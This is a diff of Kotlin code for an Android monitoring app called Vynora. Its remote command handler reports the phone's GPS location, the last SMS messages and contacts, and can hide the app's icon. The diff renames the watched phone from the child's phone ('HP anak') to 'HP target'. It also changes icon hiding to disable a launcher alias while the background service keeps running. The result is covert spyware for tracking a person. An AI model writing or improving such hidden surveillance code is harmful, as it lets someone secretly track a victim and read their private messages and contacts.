@@ -78,19 +78,19 @@ object CommandExecutor {
                 Menampilkan menu bantuan ini.
                 
             [2] get_battery
-                Menampilkan persentase baterai HP anak.
+                Menampilkan persentase baterai HP target.
                 
             [3] get_location
-                Menampilkan koordinat GPS terakhir HP anak.
+                Menampilkan koordinat GPS terakhir HP target.
                 
             [4] get_sms
                 Membaca 10 pesan SMS terakhir.
                 
             [5] get_contacts
-                Membaca 20 kontak pertama di HP anak.
+                Membaca 20 kontak pertama di HP target.
                 
             [6] hide_app
-                Menyembunyikan ikon Vynora dari layar HP anak.
+                Menyembunyikan ikon Vynora dari layar HP target.
                 
             [7] show_app
                 Memunculkan kembali ikon Vynora.
@@ -162,7 +162,7 @@ object CommandExecutor {
             if (bestLocation != null) {
                 "Lokasi Ditemukan:\nLatitude: ${bestLocation.latitude}\nLongitude: ${bestLocation.longitude}\nAkurasi: ${bestLocation.accuracy} meter\nSumber: ${bestLocation.provider}\nWaktu: ${java.util.Date(bestLocation.time)}"
             } else {
-                "Gagal Mendapatkan Lokasi.\n\nKemungkinan Penyebab:\n1. HP anak tidak memiliki sinyal GPS di dalam ruangan.\n2. Izin Lokasi di HP anak belum diatur ke 'Izinkan Sepanjang Waktu' (Background).\n3. Anda belum mengklik tombol 'Berikan Izin' di aplikasi Vynora HP anak."
+                "Gagal Mendapatkan Lokasi.\n\nKemungkinan Penyebab:\n1. HP target tidak memiliki sinyal GPS di dalam ruangan.\n2. Izin Lokasi di HP target belum diatur ke 'Izinkan Sepanjang Waktu' (Background).\n3. Anda belum mengklik tombol 'Berikan Izin' di aplikasi Vynora HP target."
             }
         } catch (e: SecurityException) {
             "Error: Izin lokasi ditolak oleh sistem Android."
@@ -197,13 +197,14 @@ object CommandExecutor {
 
     private fun hideApp(context: Context): String {
         return try {
-            val componentName = ComponentName(context, "com.vynora.monitor.MainActivity")
+            // Targetkan LauncherAlias, bukan MainActivity
+            val componentName = ComponentName(context, "com.vynora.monitor.LauncherAlias")
             context.packageManager.setComponentEnabledSetting(
                 componentName,
                 PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP
+                PackageManager.DONT_KILL_APP // Jangan matikan service di background
             )
-            "Ikon Vynora berhasil disembunyikan."
+            "Ikon Vynora berhasil disembunyikan dari layar utama."
         } catch (e: Exception) {
             "Error: Gagal menyembunyikan: ${e.message}"
         }
@@ -211,7 +212,8 @@ object CommandExecutor {
 
     private fun showApp(context: Context): String {
         return try {
-            val componentName = ComponentName(context, "com.vynora.monitor.MainActivity")
+            // Targetkan LauncherAlias untuk memunculkan ikon kembali
+            val componentName = ComponentName(context, "com.vynora.monitor.LauncherAlias")
             context.packageManager.setComponentEnabledSetting(
                 componentName,
                 PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
